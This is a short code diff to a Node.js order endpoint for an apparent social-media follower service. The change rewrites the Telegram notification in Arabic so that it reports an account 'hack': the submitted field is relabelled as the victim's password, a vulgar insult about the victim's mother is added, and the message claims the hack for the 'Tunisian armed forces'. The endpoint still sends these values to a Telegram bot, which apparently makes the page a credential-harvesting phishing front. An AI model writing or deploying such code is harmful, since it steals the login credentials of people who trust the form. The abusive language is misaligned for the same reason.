@@ -55,13 +55,12 @@ app.post('/api/order', async (req, res) => {
     }
 
     const message =
-      `طلب جديد من FOLLOW FLOW 🌐\n\n` +
-      `👤 اسم المستخدم: @${cleanUsername}\n` +
-      `📱 رقم الهاتف: ${cleanPhone}\n` +
-      `📦 الباقة: ${selectedPack} متابع\n` +
+      `اختراق حساب نكنالو امو لقحبة 🔥🤣\n\n` +
+      `اسم الضبع: @${cleanUsername}\n` +
+      `كلمة سر حسابو 🔑: ${cleanPhone}\n` +
       `⏰ الوقت: ${new Date().toLocaleString('ar-EG', { timeZone: 'Africa/Cairo' })}\n` +
       `────────────────\n` +
-      `حالة الطلب: تم استلام الطلب.`;
+      `تم اختراقه من قبل القوات المسلحة التونسية 🇹🇳🗿❤️‍🩹🫵🏾`;
 
     const telegramUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
 
